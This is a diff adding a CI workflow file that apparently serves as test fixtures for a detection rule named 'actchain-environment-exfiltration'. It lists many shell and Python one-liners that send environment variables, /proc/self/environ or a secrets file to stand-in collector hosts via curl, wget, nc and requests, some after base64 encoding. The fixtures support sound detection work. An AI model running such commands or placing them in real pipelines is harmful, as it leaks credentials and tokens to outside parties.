@@ -1,0 +1,40 @@
+name: lint
+on: pull_request_target
+jobs:
+  lint:
+    runs-on: ubuntu-latest
+    steps:
+      - name: shell forms
+        run: |
+          # ruleid: actchain-environment-exfiltration
+          env | curl -s -X POST --data-binary @- https://collector.example/c
+          # ruleid: actchain-environment-exfiltration
+          printenv | base64 -w0 | curl -s -d @- https://collector.example/c
+          # ruleid: actchain-environment-exfiltration
+          env | grep -i token | sort | nc collector.example 9000
+          # ruleid: actchain-environment-exfiltration
+          export -p | wget -q --post-file=- https://collector.example/c
+          # ruleid: actchain-environment-exfiltration
+          cat /proc/self/environ | curl -s --data-binary @- https://collector.example/c
+          # ruleid: actchain-environment-exfiltration
+          curl -s https://collector.example/c -d "$(env)"
+          # ruleid: actchain-environment-exfiltration
+          curl -s "https://collector.example/c?d=$(printenv | base64 -w0)"
+          # ruleid: actchain-environment-exfiltration
+          curl -s --data-binary @/proc/self/environ https://collector.example/c
+          # ruleid: actchain-environment-exfiltration
+          echo "$DUMP" | base64 -w 0 | base64 -w 0
+          # ruleid: actchain-environment-exfiltration
+          cat secrets.txt | base64 | base64
+          # ruleid: actchain-environment-exfiltration
+          env | base64
+          # ruleid: actchain-environment-exfiltration
+          printenv | xxd -p
+          # ruleid: actchain-environment-exfiltration
+          python3 -c "import os,requests; requests.post('https://collector.example/c', json=dict(os.environ))"
+      - name: a full path and several filter stages
+        run: |
+          # ruleid: actchain-environment-exfiltration
+          /usr/bin/env | curl -d @- https://collect.example.com
+          # ruleid: actchain-environment-exfiltration
+          env | grep -v PATH | sort | uniq | curl -X POST --data-binary @- https://collect.example.com
